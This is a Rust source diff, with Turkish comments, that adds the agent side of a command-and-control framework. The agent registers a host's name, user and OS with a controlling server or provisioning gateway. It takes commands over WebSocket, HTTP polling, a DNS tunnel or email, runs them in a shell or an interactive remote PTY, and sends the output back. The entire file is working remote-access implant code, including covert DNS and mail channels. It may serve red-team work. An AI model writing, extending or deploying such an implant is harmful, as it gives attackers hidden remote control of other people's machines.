@@ -1,3 +1,816 @@
+use std::sync::atomic::{AtomicBool, Ordering};
+use std::sync::{Arc, Mutex};
+use std::time::Duration;
+
+use crate::outbox::{Outbox, SendFn};
+use crate::shell_batch::{BatchShell, BatchState};
+use crate::shell_pty::{DataCallback, PtyShell};
+use c2_protocol::{b64_decode, b64_encode, msg};
+use futures_util::{SinkExt, StreamExt};
+use serde_json::{json, Value};
+use tokio::io::{AsyncBufReadExt, AsyncWriteExt, BufReader};
+use tokio::sync::mpsc;
+use tokio::task::JoinHandle;
+use tokio_tungstenite::tungstenite::Message;
+
+pub mod dns_client;
+pub mod download;
+pub mod mail_client;
 pub mod outbox;
 pub mod shell_batch;
 pub mod shell_pty;
+
+#[derive(clap::Args)]
+pub struct AgentArgs {
+    /// Provisioning gateway, ör. 127.0.0.1:8081. Verilirse transport ve tüm
+    /// endpoint bilgileri sunucudan alınır; diğer endpoint argümanları gerekmez.
+    #[arg(long)]
+    gateway: Option<String>,
+    /// ws://host:port — ws/http modunda gerekli, dns modunda gerekmez
+    #[arg(long)]
+    server: Option<String>,
+    #[arg(long)]
+    token: Option<String>,
+    #[arg(long)]
+    id: Option<String>,
+    #[arg(long, value_delimiter = ',')]
+    tags: Vec<String>,
+    /// ws | http-poll | dns (boşsa --dns-server'a göre seçilir)
+    #[arg(long, default_value = "")]
+    transport: String,
+    /// DNS tunnel sunucusu, ör. 127.0.0.1:5353; verilirse transport dns olur
+    #[arg(long)]
+    dns_server: Option<String>,
+    /// Mail gönderimi (SMTP), ör. 127.0.0.1:25
+    #[arg(long)]
+    mail_smtp: Option<String>,
+    /// Mail okuma: imap://host:port veya pop://host:port
+    #[arg(long)]
+    mail_read: Option<String>,
+    #[arg(long)]
+    mail_user: Option<String>,
+    #[arg(long)]
+    mail_pass: Option<String>,
+    /// Agent'ın kendi posta adresi (sunucu buraya yanıt/komut yollar)
+    #[arg(long)]
+    mail_address: Option<String>,
+    /// Sunucunun posta adresi (agent buraya gönderir)
+    #[arg(long)]
+    mail_server_address: Option<String>,
+}
+
+pub(crate) enum Event {
+    Up,
+    Down,
+    Task { id: u64, cmd: String },
+    PtyIn(Vec<u8>),
+    Resize { cols: u16, rows: u16 },
+    PtyClose,
+    Control(Value),
+}
+
+pub(crate) struct Runtime {
+    ws_url: String,
+    http_url: String,
+    token: String,
+    agent_id: String,
+    hello: Value,
+    events: mpsc::UnboundedSender<Event>,
+    out: Arc<Mutex<Option<mpsc::UnboundedSender<Value>>>>,
+    connected: Arc<AtomicBool>,
+    ws_pending: Arc<AtomicBool>,
+    poll_cancel: Arc<AtomicBool>,
+    batch: tokio::sync::Mutex<BatchShell>,
+    pty: tokio::sync::Mutex<Option<PtyShell>>,
+    outbox: Outbox,
+    /// Largest download chunk this transport can carry in one frame.
+    download_cap: usize,
+}
+
+fn spawn_ws(rt: Arc<Runtime>) {
+    if rt.ws_pending.swap(true, Ordering::SeqCst) {
+        return;
+    }
+    tokio::spawn(async move {
+        let connected = tokio_tungstenite::connect_async(rt.ws_url.as_str()).await;
+        let Ok((socket, _)) = connected else {
+            if std::env::var("C2_AGENT_DEBUG").is_ok() {
+                if let Err(error) = &connected {
+                    eprintln!("[agent] ws connect {} failed: {error}", rt.ws_url);
+                }
+            }
+            rt.ws_pending.store(false, Ordering::SeqCst);
+            let _ = rt.events.send(Event::Down);
+            return;
+        };
+        let (mut sink, mut stream) = socket.split();
+        let (tx, mut rx) = mpsc::unbounded_channel::<Value>();
+        *rt.out.lock().expect("out mutex") = Some(tx);
+        rt.connected.store(true, Ordering::SeqCst);
+        rt.ws_pending.store(false, Ordering::SeqCst);
+
+        // Writes go through their own task so a slow socket can never stall
+        // reading pings, tasks and PTY input.
+        let (write_tx, mut write_rx) = mpsc::unbounded_channel::<Message>();
+        let writer = tokio::spawn(async move {
+            while let Some(message) = write_rx.recv().await {
+                if sink.send(message).await.is_err() {
+                    break;
+                }
+            }
+            let _ = sink.close().await;
+        });
+
+        if write_tx
+            .send(Message::Text(rt.hello.to_string().into()))
+            .is_err()
+        {
+            rt.connected.store(false, Ordering::SeqCst);
+            let _ = rt.events.send(Event::Down);
+            return;
+        }
+        let _ = rt.events.send(Event::Up);
+
+        loop {
+            tokio::select! {
+                outgoing = rx.recv() => {
+                    match outgoing {
+                        Some(value) => {
+                            if write_tx
+                                .send(Message::Text(value.to_string().into()))
+                                .is_err()
+                            {
+                                break;
+                            }
+                        }
+                        None => break,
+                    }
+                }
+                incoming = stream.next() => {
+                    match incoming {
+                        Some(Ok(Message::Text(text))) => {
+                            if let Ok(value) = serde_json::from_str::<Value>(text.as_str()) {
+                                route_incoming(&rt, &value);
+                            }
+                        }
+                        Some(Ok(Message::Ping(payload))) => {
+                            let _ = write_tx.send(Message::Pong(payload));
+                        }
+                        Some(Ok(Message::Pong(_))) => {}
+                        Some(Ok(Message::Close(_))) | None | Some(Err(_)) => break,
+                        _ => {}
+                    }
+                }
+            }
+        }
+
+        drop(write_tx);
+        drop(rx);
+        let _ = tokio::time::timeout(Duration::from_secs(2), writer).await;
+        rt.connected.store(false, Ordering::SeqCst);
+        *rt.out.lock().expect("out mutex") = None;
+        let _ = rt.events.send(Event::Down);
+    });
+}
+
+pub(crate) fn route_incoming(rt: &Runtime, value: &Value) {
+    match value.get("type").and_then(Value::as_str) {
+        Some(msg::TASK) => {
+            if let (Some(id), Some(cmd)) = (
+                value.get("id").and_then(Value::as_u64),
+                value.get("cmd").and_then(Value::as_str),
+            ) {
+                let _ = rt.events.send(Event::Task {
+                    id,
+                    cmd: cmd.to_string(),
+                });
+            }
+        }
+        Some(msg::PTY_IN) => {
+            if let Some(bytes) = value
+                .get("data")
+                .and_then(Value::as_str)
+                .and_then(b64_decode)
+            {
+                let _ = rt.events.send(Event::PtyIn(bytes));
+            }
+        }
+        Some(msg::PTY_RESIZE) => {
+            if let (Some(cols), Some(rows)) = (
+                value.get("cols").and_then(Value::as_u64),
+                value.get("rows").and_then(Value::as_u64),
+            ) {
+                let _ = rt.events.send(Event::Resize {
+                    cols: cols as u16,
+                    rows: rows as u16,
+                });
+            }
+        }
+        Some(msg::PTY_CLOSE) => {
+            let _ = rt.events.send(Event::PtyClose);
+        }
+        Some(msg::DOWNLOAD) => {
+            let _ = rt.events.send(Event::Control(value.clone()));
+        }
+        _ => {}
+    }
+}
+
+fn start_poll(rt: Arc<Runtime>) -> JoinHandle<()> {
+    tokio::spawn(async move {
+        let client = reqwest::Client::new();
+        let (tx, mut rx) = mpsc::unbounded_channel::<Value>();
+        *rt.out.lock().expect("out mutex") = Some(tx);
+        rt.connected.store(true, Ordering::SeqCst);
+        rt.poll_cancel.store(false, Ordering::SeqCst);
+
+        let poster = {
+            let client = client.clone();
+            let base = rt.http_url.clone();
+            let token = rt.token.clone();
+            let agent_id = rt.agent_id.clone();
+            let cancel = rt.poll_cancel.clone();
+            tokio::spawn(async move {
+                while let Some(value) = rx.recv().await {
+                    if cancel.load(Ordering::SeqCst) {
+                        break;
+                    }
+                    let body = translate_outbound(&agent_id, &value);
+                    let _ = client
+                        .post(format!("{base}/result"))
+                        .bearer_auth(&token)
+                        .json(&body)
+                        .send()
+                        .await;
+                }
+            })
+        };
+
+        let heartbeat = {
+            let client = client.clone();
+            let base = rt.http_url.clone();
+            let token = rt.token.clone();
+            let hello = rt.hello.clone();
+            let agent_id = rt.agent_id.clone();
+            let cancel = rt.poll_cancel.clone();
+            tokio::spawn(async move {
+                let mut tick = tokio::time::interval(Duration::from_secs(15));
+                loop {
+                    tick.tick().await;
+                    if cancel.load(Ordering::SeqCst) {
+                        break;
+                    }
+                    let body = json!({
+                        "agent": agent_id,
+                        "host": hello.get("host").cloned().unwrap_or(Value::Null),
+                        "user": hello.get("user").cloned().unwrap_or(Value::Null),
+                        "os": hello.get("os").cloned().unwrap_or(Value::Null),
+                        "tags": hello.get("tags").cloned().unwrap_or(Value::Null),
+                    });
+                    let _ = client
+                        .post(format!("{base}/heartbeat"))
+                        .bearer_auth(&token)
+                        .json(&body)
+                        .send()
+                        .await;
+                }
+            })
+        };
+
+        while !rt.poll_cancel.load(Ordering::SeqCst) {
+            let response = client
+                .get(format!("{}/poll?agent={}", rt.http_url, rt.agent_id))
+                .bearer_auth(&rt.token)
+                .send()
+                .await;
+            if let Ok(response) = response {
+                if let Ok(value) = response.json::<Value>().await {
+                    if let Some(tasks) = value.get("tasks").and_then(Value::as_array) {
+                        for task in tasks {
+                            if let (Some(id), Some(cmd)) = (
+                                task.get("id").and_then(Value::as_u64),
+                                task.get("cmd").and_then(Value::as_str),
+                            ) {
+                                let _ = rt.events.send(Event::Task {
+                                    id,
+                                    cmd: cmd.to_string(),
+                                });
+                            }
+                        }
+                    }
+                    if let Some(chunks) = value.get("ptyIn").and_then(Value::as_array) {
+                        for chunk in chunks {
+                            if let Some(bytes) = chunk.as_str().and_then(b64_decode) {
+                                let _ = rt.events.send(Event::PtyIn(bytes));
+                            }
+                        }
+                    }
+                    if let Some(items) = value.get("control").and_then(Value::as_array) {
+                        for item in items {
+                            let _ = rt.events.send(Event::Control(item.clone()));
+                        }
+                    }
+                }
+            }
+        }
+
+        poster.abort();
+        heartbeat.abort();
+        rt.connected.store(false, Ordering::SeqCst);
+    })
+}
+
+pub(crate) fn translate_outbound(agent_id: &str, value: &Value) -> Value {
+    match value.get("type").and_then(Value::as_str) {
+        Some(msg::DONE) => json!({
+            "type": msg::DONE,
+            "agent": agent_id,
+            "task": value.get("task").cloned().unwrap_or(Value::Null),
+            "state": value.get("state").cloned().unwrap_or(Value::Null),
+            "exitCode": value.get("exitCode").cloned().unwrap_or(Value::Null),
+            "output": value.get("output").cloned().unwrap_or(Value::Null),
+        }),
+        Some(msg::PTY_OUT) => json!({
+            "agent": agent_id,
+            "kind": "pty-out",
+            "data": value.get("data").cloned().unwrap_or(Value::Null),
+        }),
+        _ => {
+            let mut copy = value.clone();
+            if let Some(object) = copy.as_object_mut() {
+                object.insert("agent".to_string(), json!(agent_id));
+            }
+            copy
+        }
+    }
+}
+
+async fn handle_task(rt: Arc<Runtime>, id: u64, cmd: String) {
+    let mut shell = rt.batch.lock().await;
+    let result = shell.run(&cmd, id).await;
+    drop(shell);
+    let state = match result.state {
+        BatchState::Done => "done",
+        BatchState::Error => "error",
+        BatchState::Timeout => "timeout",
+    };
+    let payload = json!({
+        "type": msg::DONE,
+        "task": id,
+        "state": state,
+        "exitCode": result.exit_code,
+        "output": result.output,
+    });
+    rt.outbox.enqueue(payload.to_string());
+}
+
+fn pty_callback(rt: &Arc<Runtime>) -> DataCallback {
+    let out = rt.out.clone();
+    Arc::new(move |bytes: Vec<u8>| {
+        let value = json!({ "type": msg::PTY_OUT, "data": b64_encode(&bytes) });
+        if let Some(tx) = out.lock().expect("out mutex").clone() {
+            let _ = tx.send(value);
+        }
+    })
+}
+
+async fn pty_write(rt: &Arc<Runtime>, bytes: &[u8]) {
+    let mut guard = rt.pty.lock().await;
+    if guard.is_none() {
+        match PtyShell::spawn(120, 30, pty_callback(rt)) {
+            Ok(shell) => *guard = Some(shell),
+            Err(_) => return,
+        }
+    }
+    if let Some(shell) = guard.as_mut() {
+        shell.write(bytes);
+    }
+}
+
+async fn pty_resize(rt: &Arc<Runtime>, cols: u16, rows: u16) {
+    let mut guard = rt.pty.lock().await;
+    if guard.is_none() {
+        if let Ok(shell) = PtyShell::spawn(cols, rows, pty_callback(rt)) {
+            *guard = Some(shell);
+            return;
+        }
+    }
+    if let Some(shell) = guard.as_mut() {
+        shell.resize(cols, rows);
+    }
+}
+
+async fn pty_close(rt: &Arc<Runtime>) {
+    let mut guard = rt.pty.lock().await;
+    if let Some(mut shell) = guard.take() {
+        shell.kill();
+    }
+}
+
+#[derive(Clone)]
+struct Resolved {
+    transport: String,
+    ws_url: String,
+    http_url: String,
+    force_poll: bool,
+    dns_server: Option<String>,
+    mail: Option<(c2_mail::MailConfig, String, String)>,
+}
+
+fn resolved_from_args(args: &AgentArgs) -> Result<Resolved, String> {
+    let inferred_mail = args.mail_read.as_deref().and_then(|read| {
+        c2_mail::parse_read(read).ok().map(|(kind, _)| match kind {
+            c2_mail::ReadKind::Imap => "mail-imap",
+            c2_mail::ReadKind::Pop => "mail-pop",
+        })
+    });
+    let transport = if args.transport.is_empty() {
+        if args.dns_server.is_some() {
+            "dns".to_string()
+        } else {
+            inferred_mail.unwrap_or("ws").to_string()
+        }
+    } else {
+        args.transport.clone()
+    };
+    let is_dns = transport.eq_ignore_ascii_case("dns");
+    let is_mail = transport.to_ascii_lowercase().starts_with("mail");
+    if is_dns && args.dns_server.is_none() {
+        return Err("--transport dns icin --dns-server gerekli".to_string());
+    }
+    if is_mail {
+        let absent: Vec<&str> = [
+            (args.mail_smtp.is_none(), "--mail-smtp"),
+            (args.mail_read.is_none(), "--mail-read"),
+            (args.mail_user.is_none(), "--mail-user"),
+            (args.mail_pass.is_none(), "--mail-pass"),
+            (args.mail_address.is_none(), "--mail-address"),
+            (args.mail_server_address.is_none(), "--mail-server-address"),
+        ]
+        .into_iter()
+        .filter_map(|(missing, flag)| missing.then_some(flag))
+        .collect();
+        if !absent.is_empty() {
+            return Err(format!("mail icin eksik parametre: {}", absent.join(", ")));
+        }
+    }
+    if !is_dns && !is_mail && args.server.is_none() {
+        return Err(
+            "ws/http icin --server gerekli (veya --dns-server / mail parametreleri, ya da --gateway)"
+                .to_string(),
+        );
+    }
+    let server_url = args.server.as_deref().unwrap_or("");
+    let ws_url = server_url
+        .replacen("http", "ws", 1)
+        .trim_end_matches('/')
+        .to_string();
+    let http_url = server_url
+        .replacen("ws", "http", 1)
+        .trim_end_matches('/')
+        .to_string();
+    let mail = if is_mail {
+        let config = c2_mail::MailConfig::new(
+            args.mail_smtp.as_deref().expect("checked above"),
+            args.mail_read.as_deref().expect("checked above"),
+            args.mail_user.as_deref().expect("checked above"),
+            args.mail_pass.as_deref().expect("checked above"),
+        )
+        .map_err(|error| format!("mail: {error}"))?;
+        Some((
+            config,
+            args.mail_address.clone().expect("checked above"),
+            args.mail_server_address.clone().expect("checked above"),
+        ))
+    } else {
+        None
+    };
+    Ok(Resolved {
+        transport,
+        ws_url,
+        http_url,
+        force_poll: false,
+        dns_server: args.dns_server.clone(),
+        mail,
+    })
+}
+
+fn mail_from_config(value: &Value) -> Option<(c2_mail::MailConfig, String, String)> {
+    let field = |name: &str| value.get(name).and_then(Value::as_str).map(str::to_string);
+    let smtp = field("smtp")?;
+    let read = field("read")?;
+    let user = field("user")?;
+    let pass = field("pass")?;
+    let address = field("address")?;
+    let server_address = field("serverAddress")?;
+    let config = c2_mail::MailConfig::new(&smtp, &read, &user, &pass).ok()?;
+    Some((config, address, server_address))
+}
+
+fn resolved_from_config(config: &Value, hello: &mut Value) -> Result<Resolved, String> {
+    let transport = config
+        .get("transport")
+        .and_then(Value::as_str)
+        .unwrap_or("ws")
+        .to_string();
+    let ws_url = config
+        .get("wsUrl")
+        .and_then(Value::as_str)
+        .unwrap_or_default()
+        .to_string();
+    let http_url = config
+        .get("httpUrl")
+        .and_then(Value::as_str)
+        .unwrap_or_default()
+        .to_string();
+    let dns_server = config
+        .get("dnsServer")
+        .and_then(Value::as_str)
+        .map(str::to_string);
+    let mail = config
+        .get("mail")
+        .filter(|value| !value.is_null())
+        .and_then(mail_from_config);
+    if let Some((_, address, _)) = &mail {
+        hello["mailbox"] = json!(address);
+    }
+    let is_dns = transport.eq_ignore_ascii_case("dns");
+    let is_mail = transport.to_ascii_lowercase().starts_with("mail");
+    if is_dns && dns_server.is_none() {
+        return Err("provision: dns endpoint eksik".to_string());
+    }
+    if is_mail && mail.is_none() {
+        return Err("provision: mail ayarlari eksik".to_string());
+    }
+    if !is_dns && !is_mail && ws_url.is_empty() {
+        return Err("provision: ws endpoint eksik".to_string());
+    }
+    Ok(Resolved {
+        force_poll: transport.eq_ignore_ascii_case("poll"),
+        transport,
+        ws_url,
+        http_url,
+        dns_server,
+        mail,
+    })
+}
+
+async fn provision_loop(gateway: &str, hello: &Value) -> Value {
+    loop {
+        let result = tokio::select! {
+            _ = tokio::signal::ctrl_c() => std::process::exit(0),
+            result = try_provision(gateway, hello) => result,
+        };
+        match result {
+            Ok(config) => return config,
+            Err(error) => {
+                eprintln!("provision: {error} (5 sn sonra tekrar)");
+                tokio::select! {
+                    _ = tokio::signal::ctrl_c() => std::process::exit(0),
+                    _ = tokio::time::sleep(Duration::from_secs(5)) => {}
+                }
+            }
+        }
+    }
+}
+
+async fn try_provision(gateway: &str, hello: &Value) -> Result<Value, String> {
+    let mut stream = tokio::time::timeout(
+        Duration::from_secs(10),
+        tokio::net::TcpStream::connect(gateway),
+    )
+    .await
+    .map_err(|_| format!("gateway connect timeout {gateway}"))?
+    .map_err(|error| format!("gateway connect {gateway}: {error}"))?;
+    let request = json!({
+        "type": "provision",
+        "token": hello.get("token").cloned().unwrap_or(Value::Null),
+        "id": hello.get("id").cloned().unwrap_or(Value::Null),
+        "host": hello.get("host").cloned().unwrap_or(Value::Null),
+        "user": hello.get("user").cloned().unwrap_or(Value::Null),
+        "os": hello.get("os").cloned().unwrap_or(Value::Null),
+        "tags": hello.get("tags").cloned().unwrap_or(Value::Null),
+    });
+    let mut line = request.to_string();
+    line.push('\n');
+    stream
+        .write_all(line.as_bytes())
+        .await
+        .map_err(|error| format!("gateway write: {error}"))?;
+    let mut reader = BufReader::new(stream);
+    let mut reply = String::new();
+    let read = tokio::time::timeout(Duration::from_secs(10), reader.read_line(&mut reply))
+        .await
+        .map_err(|_| "provision reply timeout".to_string())?
+        .map_err(|error| format!("gateway read: {error}"))?;
+    if read == 0 {
+        return Err("gateway closed".to_string());
+    }
+    let value: Value = serde_json::from_str(reply.trim()).map_err(|error| error.to_string())?;
+    if value.get("type").and_then(Value::as_str) != Some("provision") {
+        return Err(value
+            .get("error")
+            .and_then(Value::as_str)
+            .unwrap_or("provision failed")
+            .to_string());
+    }
+    Ok(value.get("config").cloned().unwrap_or(value))
+}
+
+pub async fn run(args: AgentArgs) {
+    let token = args
+        .token
+        .clone()
+        .or_else(|| std::env::var("C2_TOKEN").ok())
+        .filter(|value| !value.is_empty());
+    let Some(token) = token else {
+        eprintln!("usage: c2 agent --gateway <host:port> --token <t> [--id name] [--tags a,b]");
+        std::process::exit(1);
+    };
+
+    let agent_id = args
+        .id
+        .clone()
+        .or_else(|| std::env::var("COMPUTERNAME").ok())
+        .unwrap_or_else(|| "agent".to_string());
+    let host = std::env::var("COMPUTERNAME").unwrap_or_else(|_| agent_id.clone());
+    let user = std::env::var("USERNAME").unwrap_or_else(|_| "user".to_string());
+    let mut hello = json!({
+        "type": msg::HELLO,
+        "token": token,
+        "id": agent_id.clone(),
+        "host": host,
+        "user": user,
+        "os": std::env::consts::OS,
+        "tags": args.tags.clone(),
+    });
+    if let Some(mailbox) = &args.mail_address {
+        hello["mailbox"] = json!(mailbox);
+    }
+
+    let resolved = match args.gateway.clone() {
+        Some(gateway) => {
+            let config = provision_loop(&gateway, &hello).await;
+            match resolved_from_config(&config, &mut hello) {
+                Ok(resolved) => resolved,
+                Err(error) => {
+                    eprintln!("provision: {error}");
+                    std::process::exit(1);
+                }
+            }
+        }
+        None => match resolved_from_args(&args) {
+            Ok(resolved) => resolved,
+            Err(error) => {
+                eprintln!("{error}");
+                std::process::exit(1);
+            }
+        },
+    };
+
+    let (events, mut events_rx) = mpsc::unbounded_channel::<Event>();
+    let out: Arc<Mutex<Option<mpsc::UnboundedSender<Value>>>> = Arc::new(Mutex::new(None));
+    let send: SendFn = {
+        let out = out.clone();
+        Arc::new(move |payload: String| {
+            let out = out.clone();
+            Box::pin(async move {
+                let value: Value = serde_json::from_str(&payload).unwrap_or(Value::Null);
+                let sender = out.lock().expect("out mutex").clone();
+                match sender {
+                    Some(tx) => tx.send(value).map_err(|_| "closed".to_string()),
+                    None => Err("no-transport".to_string()),
+                }
+            })
+        })
+    };
+    let outbox = Outbox::spawn(send, Duration::from_secs(2));
+
+    if std::env::var("C2_AGENT_DEBUG").is_ok() {
+        eprintln!(
+            "[agent {}] transport={} ws={} http={} dns={:?} mail={}",
+            std::time::SystemTime::now()
+                .duration_since(std::time::UNIX_EPOCH)
+                .map(|value| value.as_millis())
+                .unwrap_or(0),
+            resolved.transport,
+            resolved.ws_url,
+            resolved.http_url,
+            resolved.dns_server,
+            resolved.mail.is_some()
+        );
+    }
+    let transport_dns = resolved.transport.eq_ignore_ascii_case("dns");
+    let transport_mail = resolved.transport.to_ascii_lowercase().starts_with("mail");
+    let rt = Arc::new(Runtime {
+        ws_url: resolved.ws_url.clone(),
+        http_url: resolved.http_url.clone(),
+        token: hello
+            .get("token")
+            .and_then(Value::as_str)
+            .unwrap_or_default()
+            .to_string(),
+        agent_id,
+        hello,
+        events,
+        out,
+        connected: Arc::new(AtomicBool::new(false)),
+        ws_pending: Arc::new(AtomicBool::new(false)),
+        poll_cancel: Arc::new(AtomicBool::new(false)),
+        batch: tokio::sync::Mutex::new(BatchShell::new()),
+        pty: tokio::sync::Mutex::new(None),
+        outbox,
+        download_cap: if transport_dns {
+            // Query names carry 35 bytes per packet and the server reassembles
+            // at most MAX_FRAME_CHUNKS of them.
+            1000
+        } else if transport_mail {
+            16 * 1024
+        } else {
+            usize::MAX
+        },
+    });
+
+    if transport_dns {
+        let server = resolved.dns_server.clone().expect("resolved");
+        // The DNS loop only moves frames; task execution stays on the event
+        // loop below, exactly like the WS and poll transports.
+        tokio::spawn(dns_client::run(rt.clone(), server));
+    } else if transport_mail {
+        let (config, address, server_address) = resolved.mail.clone().expect("resolved");
+        tokio::spawn(mail_client::run(
+            rt.clone(),
+            config,
+            address,
+            server_address,
+        ));
+    } else if resolved.force_poll || std::env::var("C2_FORCE_POLL").ok().as_deref() == Some("1") {
+        let _poll = start_poll(rt.clone());
+    } else {
+        spawn_ws(rt.clone());
+    }
+
+    let mut failures: u32 = 0;
+    let mut poll_handle: Option<JoinHandle<()>> = None;
+    let mut stdin_open = true;
+    let mut lines = tokio::io::BufReader::new(tokio::io::stdin()).lines();
+
+    loop {
+        tokio::select! {
+            _ = tokio::signal::ctrl_c() => {
+                pty_close(&rt).await;
+                std::process::exit(0);
+            }
+            line = lines.next_line(), if stdin_open => {
+                match line {
+                    Ok(Some(text)) => {
+                        if matches!(text.trim(), "exit" | "quit") {
+                            pty_close(&rt).await;
+                            std::process::exit(0);
+                        }
+                    }
+                    _ => stdin_open = false,
+                }
+            }
+            maybe_event = events_rx.recv() => {
+                let Some(event) = maybe_event else { break };
+                match event {
+                    Event::Up => {
+                        failures = 0;
+                        rt.poll_cancel.store(true, Ordering::SeqCst);
+                        if let Some(handle) = poll_handle.take() {
+                            handle.abort();
+                        }
+                    }
+                    Event::Down => {
+                        failures += 1;
+                        if failures >= 3 && poll_handle.is_none() {
+                            poll_handle = Some(start_poll(rt.clone()));
+                        }
+                        let delay = if poll_handle.is_some() {
+                            Duration::from_secs(30)
+                        } else {
+                            Duration::from_secs(5)
+                        };
+                        let retry = rt.clone();
+                        tokio::spawn(async move {
+                            tokio::time::sleep(delay).await;
+                            if !retry.connected.load(Ordering::SeqCst) {
+                                spawn_ws(retry);
+                            }
+                        });
+                    }
+                    Event::Task { id, cmd } => {
+                        tokio::spawn(handle_task(rt.clone(), id, cmd));
+                    }
+                    Event::PtyIn(bytes) => pty_write(&rt, &bytes).await,
+                    Event::Resize { cols, rows } => pty_resize(&rt, cols, rows).await,
+                    Event::PtyClose => pty_close(&rt).await,
+                    Event::Control(value) => {
+                        tokio::spawn(download::handle(rt.clone(), value));
+                    }
+                }
+            }
+        }
+    }
+}
